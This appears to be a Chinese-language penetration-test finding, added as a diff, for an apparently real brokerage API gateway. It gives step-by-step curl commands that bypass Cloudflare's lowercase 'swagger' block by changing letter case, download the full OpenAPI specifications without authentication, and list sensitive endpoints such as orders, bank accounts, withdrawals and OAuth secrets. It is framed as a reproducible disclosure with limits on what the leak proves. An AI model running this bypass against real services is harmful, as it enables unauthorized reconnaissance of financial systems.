@@ -1,0 +1,74 @@
+## 结论
+`IOL.Gateway.API`（ASP.NET Core + Swashbuckle）把 Swagger UI 与规范文件发布在公网，
+前置 Cloudflare 只对**全小写子串 `swagger`**做关键字拦截；把路径段改成 `Swagger`
+即绕过边缘，未认证下载完整 v1（1.46MB / 299 路径）与 v2（207KB / 40 路径）OpenAPI 3.0.1 规范。
+规范暴露下单、组合、余额、对账单、客户个人数据、银行账户、转账、FCI、Caucion、
+OAuth TOTP 密钥管理等全部交易/账户端点及参数模型，并泄露内部 OAuth 上游主机名。
+
+## 前置条件
+- 目标 443 可达，Cloudflare 前置；零 Cookie、零 Authorization。
+- 小写 `swagger` 路径被 CDN 拦（返回 403 + `<title>Attention Required! | Cloudflare</title>`）
+  —— 这是「边缘拦」判据，**不是**端点不存在。
+- 本机挂系统代理 / fake-ip 时必须 `curl --noproxy '*'`，否则代理页会造出假 200。
+
+## 复现步骤
+
+### 1) 定位 Swagger UI
+```bash
+for p in /Swagger /swagger /SWAGGER /Swagger/index.html; do
+  curl -sk --noproxy '*' -o /dev/null -w "$p %{http_code} %{size_download} %{redirect_url}\n" "https://<HOST>$p"
+done
+```
+实测：`/Swagger` → 301 → `Swagger/index.html`；`/Swagger/index.html` → 200 / 1828B。
+
+### 2) 从 UI 的 JS 读规范地址
+```bash
+curl -sk --noproxy '*' 'https://<HOST>/Swagger/index.js' | grep -oE '"url":"[^"]+"'
+# urls = ["/swagger/v1/swagger.json", "/swagger/v2/swagger.json"]
+```
+
+### 3) 基线（必须留证）
+```bash
+curl -sk --noproxy '*' -o /dev/null -w '%{http_code} %{size_download}\n' \
+  'https://<HOST>/swagger/v1/swagger.json'
+# 403 / 5668B / <title>Attention Required! | Cloudflare</title>
+```
+
+### 4) 大小写绕过下载
+```bash
+curl -sk --noproxy '*' -o v1.json -w '%{http_code} %{size_download}\n' 'https://<HOST>/Swagger/v1/Swagger.json'
+curl -sk --noproxy '*' -o v2.json -w '%{http_code} %{size_download}\n' 'https://<HOST>/Swagger/v2/Swagger.json'
+```
+实测：v1 → 200 / 1,458,309B `application/json`，`info.title=IOL.Gateway.API`，paths=299；
+v2 → 200 / 206,822B，`version=2.0`，paths=40。
+
+### 5) 生成攻击面清单
+```bash
+python3 - <<'EOF'
+import json
+for f in ('v1.json','v2.json'):
+    d=json.load(open(f)); print(f, d.get('info',{}).get('title'), len(d.get('paths',{})),'paths')
+    for p,ops in d['paths'].items():
+        print(' ', p, ','.join(k.upper() for k in ops if k.lower() in ('get','post','put','patch','delete')))
+    print(' securitySchemes:', d.get('components',{}).get('securitySchemes'))
+EOF
+```
+本实例 v1 关键路径：`/Orders`（POST 下单）、`/balances`、`/Statement`、
+`/Customer/personal-data`、`/bank-accounts`、`/withdrawals`、`/OAuth/secret`、`/v2/token`；
+`securitySchemes = {"Bearer": {type: http, scheme: bearer, bearerFormat: JWT}}`。
+
+## 判据
+1. `/Swagger/index.html` 200 且是 Swagger UI 页面。
+2. 同规范的小写路径 403 且带 CDN 拦截页特征；改大小写后 200 且 `Content-Type: application/json`。
+3. 响应体可 JSON 解析并含 `paths` / `info.title`（排除 SPA fallback 的 HTML）。
+
+## 常见失败原因
+- 只测小写路径 → 一直 403，误判「没有 Swagger」。
+- 只改文件名不改目录（`/swagger/v1/Swagger.json` 仍被拦）；需路径段与文件名**同时**改大小写，
+  或用全大写 `/SWAGGER/V1/SWAGGER.JSON`。
+- 把 SPA 返回的 index.html（200 但 `text/html`）当作规范：必须校验 content-type 并尝试 `json.loads`。
+- 未加 `--noproxy '*'` 导致代理页假 200。
+
+## 边界
+规范泄露只提供接口地图与参数模型，本身不含业务数据；多数端点仍需 Bearer。
+不要据此宣称「可读取客户余额」，必须对具体端点另做未授权验证。
